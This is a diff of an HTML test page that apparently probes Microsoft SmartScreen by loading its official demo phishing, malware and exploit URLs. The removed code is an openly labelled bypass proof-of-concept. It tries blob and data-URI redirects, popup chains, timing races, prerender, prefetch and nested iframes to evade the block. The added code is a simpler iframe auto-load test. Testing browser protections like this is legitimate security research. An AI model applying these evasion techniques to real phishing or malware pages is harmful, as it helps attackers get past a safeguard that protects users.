@@ -3,202 +3,45 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>SmartScreen Bypass Test</title>
+<title>SmartScreen Iframe Auto Test</title>
 <style>
-body{font-family:monospace;padding:10px;background:#111;color:#0f0;font-size:13px}
-button{display:block;width:100%;margin:3px 0;padding:8px;background:#222;color:#0f0;border:1px solid #0f0;font-size:12px;text-align:left}
-button:active{background:#0f0;color:#000}
-h2{color:#ff0;margin:16px 0 4px;font-size:14px}
-h3{color:#f80;margin:12px 0 4px;font-size:13px}
-select{background:#222;color:#0f0;border:1px solid #0f0;padding:4px;width:100%;font-family:monospace;font-size:12px}
-iframe{width:100%;height:250px;border:2px solid #f00;margin:4px 0}
-#log{background:#000;border:1px solid #333;padding:6px;margin-top:12px;max-height:180px;overflow-y:auto;font-size:11px;white-space:pre-wrap}
+body{font-family:monospace;padding:10px;background:#111;color:#0f0;font-size:12px}
+h3{color:#ff0;margin:10px 0 4px}
+iframe{width:100%;height:200px;border:2px solid #f00;margin:4px 0}
+.label{color:#f80;margin:4px 0 2px}
 </style>
 </head>
 <body>
+<h2>SmartScreen Iframe Auto-Load</h2>
+<p>Semua iframe load otomatis. Cek mana yang muncul content vs blocked.</p>
 
-<h2>SmartScreen Bypass PoC</h2>
-<p>Select target:</p>
-<select id="target">
-<option value="https://demo.smartscreen.msft.net/phishingdemo.html">Phishing</option>
-<option value="https://demo.smartscreen.msft.net/other/malware.html">Malware</option>
-<option value="https://demo.smartscreen.msft.net/other/exploit.html">Exploit</option>
-<option value="https://demo.smartscreen.msft.net/other/exploit_frame.html">Malvertising</option>
-<option value="https://demo.smartscreen.msft.net/other/areyousure.html">Suspicious</option>
-<option value="https://demo.smartscreen.msft.net/download/malwaredemo/freevideo.exe">Blocked Download</option>
-</select>
+<h3>Phishing</h3>
+<div class="label">standard iframe</div>
+<iframe src="https://demo.smartscreen.msft.net/phishingdemo.html"></iframe>
+<div class="label">sandboxed (allow-scripts)</div>
+<iframe sandbox="allow-scripts" src="https://demo.smartscreen.msft.net/phishingdemo.html"></iframe>
+<div class="label">sandboxed (scripts+same-origin)</div>
+<iframe sandbox="allow-scripts allow-same-origin" src="https://demo.smartscreen.msft.net/phishingdemo.html"></iframe>
 
-<h2>1. Baseline (top-level, harus di-block)</h2>
-<button onclick="go(T())">direct navigate</button>
+<h3>Malware</h3>
+<div class="label">standard iframe</div>
+<iframe src="https://demo.smartscreen.msft.net/other/malware.html"></iframe>
+<div class="label">sandboxed (allow-scripts)</div>
+<iframe sandbox="allow-scripts" src="https://demo.smartscreen.msft.net/other/malware.html"></iframe>
 
-<h2>2. Iframe variants</h2>
-<button onclick="ifr(T(),'')">standard iframe</button>
-<button onclick="ifr(T(),'allow-scripts')">sandboxed (allow-scripts)</button>
-<button onclick="ifr(T(),'allow-scripts allow-same-origin')">sandboxed (scripts+same-origin)</button>
-<button onclick="ifr(T(),'allow-scripts allow-top-navigation')">sandboxed (scripts+top-nav)</button>
+<h3>Exploit</h3>
+<div class="label">standard iframe</div>
+<iframe src="https://demo.smartscreen.msft.net/other/exploit.html"></iframe>
+<div class="label">sandboxed (allow-scripts)</div>
+<iframe sandbox="allow-scripts" src="https://demo.smartscreen.msft.net/other/exploit.html"></iframe>
 
-<h2>3. Blob/Data chain → iframe</h2>
-<button onclick="blobIfr(T())">blob iframe redirect</button>
-<button onclick="dataIfr(T())">data URI iframe redirect</button>
-<button onclick="blobMeta(T())">blob iframe meta refresh</button>
+<h3>Malvertising</h3>
+<div class="label">standard iframe</div>
+<iframe src="https://demo.smartscreen.msft.net/other/exploit_frame.html"></iframe>
 
-<h2>4. Window.open variants</h2>
-<button onclick="pop(T())">window.open direct</button>
-<button onclick="blobPop(T())">window.open blob redirect</button>
-<button onclick="dataPop(T())">window.open data URI redirect</button>
+<h3>Suspicious</h3>
+<div class="label">standard iframe</div>
+<iframe src="https://demo.smartscreen.msft.net/other/areyousure.html"></iframe>
 
-<h2>5. Timing / race</h2>
-<button onclick="race(T(),50)">open → replace safe @50ms</button>
-<button onclick="race(T(),200)">open → replace safe @200ms</button>
-<button onclick="delayIfr(T())">iframe safe → swap bad @2s</button>
-
-<h2>6. Navigation tricks</h2>
-<button onclick="metaNav(T())">meta refresh</button>
-<button onclick="anchorNav(T())">create anchor + click()</button>
-<button onclick="formNav(T())">form submit GET</button>
-<button onclick="histNav(T())">pushState → replace bad</button>
-<button onclick="assignNav(T())">location.assign</button>
-
-<h2>7. Prerender / Prefetch</h2>
-<button onclick="prerender(T())">speculation rules prerender</button>
-<button onclick="prefetch(T())">link prefetch → navigate</button>
-
-<h2>8. Nested</h2>
-<button onclick="nestedIfr(T())">iframe → iframe → bad URL</button>
-<button onclick="ifrPop(T())">iframe → window.open bad</button>
-
-<div id="frames"></div>
-<div id="log"></div>
-
-<script>
-var T=()=>document.getElementById('target').value;
-var FC=document.getElementById('frames');
-var L=m=>{var d=document.getElementById('log');d.textContent=new Date().toTimeString().slice(0,8)+' '+m+'\n'+d.textContent};
-
-function go(u){L('direct: '+u);location.href=u}
-
-function ifr(u,sb){
-    L('iframe'+(sb?' sandbox='+sb:'')+': '+u);
-    var f=document.createElement('iframe');
-    f.src=u;
-    if(sb)f.sandbox=sb;
-    FC.appendChild(f);
-    f.onload=()=>L('iframe loaded');
-}
-
-function blobIfr(u){
-    L('blob iframe→'+u);
-    var b=new Blob(['<script>location.href="'+u+'"<\/script>'],{type:'text/html'});
-    var f=document.createElement('iframe');
-    f.src=URL.createObjectURL(b);
-    FC.appendChild(f);
-}
-
-function dataIfr(u){
-    L('data iframe→'+u);
-    var f=document.createElement('iframe');
-    f.src='data:text/html,<script>location.href="'+u+'"<\/script>';
-    FC.appendChild(f);
-}
-
-function blobMeta(u){
-    L('blob meta→'+u);
-    var b=new Blob(['<meta http-equiv="refresh" content="0;url='+u+'">'],{type:'text/html'});
-    var f=document.createElement('iframe');
-    f.src=URL.createObjectURL(b);
-    FC.appendChild(f);
-}
-
-function pop(u){L('window.open: '+u);window.open(u)}
-
-function blobPop(u){
-    L('blob popup→'+u);
-    var b=new Blob(['<script>location.href="'+u+'"<\/script>'],{type:'text/html'});
-    window.open(URL.createObjectURL(b));
-}
-
-function dataPop(u){
-    L('data popup→'+u);
-    window.open('data:text/html,<script>location.href="'+u+'"<\/script>');
-}
-
-function race(u,ms){
-    L('race: open bad→replace @'+ms);
-    var w=window.open(u);
-    setTimeout(()=>{try{w.location.replace('https://example.com');L('replaced')}catch(e){L('ERR:'+e.message)}},ms);
-}
-
-function delayIfr(u){
-    L('delay iframe swap→'+u);
-    var f=document.createElement('iframe');
-    f.src='https://example.com';
-    FC.appendChild(f);
-    setTimeout(()=>{f.src=u;L('swapped')},2000);
-}
-
-function metaNav(u){
-    L('meta refresh→'+u);
-    var m=document.createElement('meta');
-    m.httpEquiv='refresh';m.content='0;url='+u;
-    document.head.appendChild(m);
-}
-
-function anchorNav(u){
-    L('anchor click→'+u);
-    var a=document.createElement('a');
-    a.href=u;document.body.appendChild(a);a.click();
-}
-
-function formNav(u){
-    L('form submit→'+u);
-    var f=document.createElement('form');
-    f.action=u;f.method='GET';
-    document.body.appendChild(f);f.submit();
-}
-
-function histNav(u){
-    L('pushState→replace→'+u);
-    history.pushState({},'','/safe');
-    setTimeout(()=>location.replace(u),300);
-}
-
-function assignNav(u){L('assign→'+u);location.assign(u)}
-
-function prerender(u){
-    L('prerender→'+u);
-    var s=document.createElement('script');
-    s.type='speculationrules';
-    s.textContent=JSON.stringify({prerender:[{source:'list',urls:[u]}]});
-    document.head.appendChild(s);
-    setTimeout(()=>location.href=u,1000);
-}
-
-function prefetch(u){
-    L('prefetch→'+u);
-    var l=document.createElement('link');
-    l.rel='prefetch';l.href=u;
-    document.head.appendChild(l);
-    setTimeout(()=>location.href=u,1000);
-}
-
-function nestedIfr(u){
-    L('nested iframe→'+u);
-    var inner='<iframe src="'+u+'"></iframe>';
-    var b=new Blob([inner],{type:'text/html'});
-    var f=document.createElement('iframe');
-    f.src=URL.createObjectURL(b);
-    FC.appendChild(f);
-}
-
-function ifrPop(u){
-    L('iframe→popup→'+u);
-    var html='<script>window.open("'+u+'")<\/script>';
-    var b=new Blob([html],{type:'text/html'});
-    var f=document.createElement('iframe');
-    f.sandbox='allow-scripts allow-popups';
-    f.src=URL.createObjectURL(b);
-    FC.appendChild(f);
-}
-</script>
 </body>
 </html>
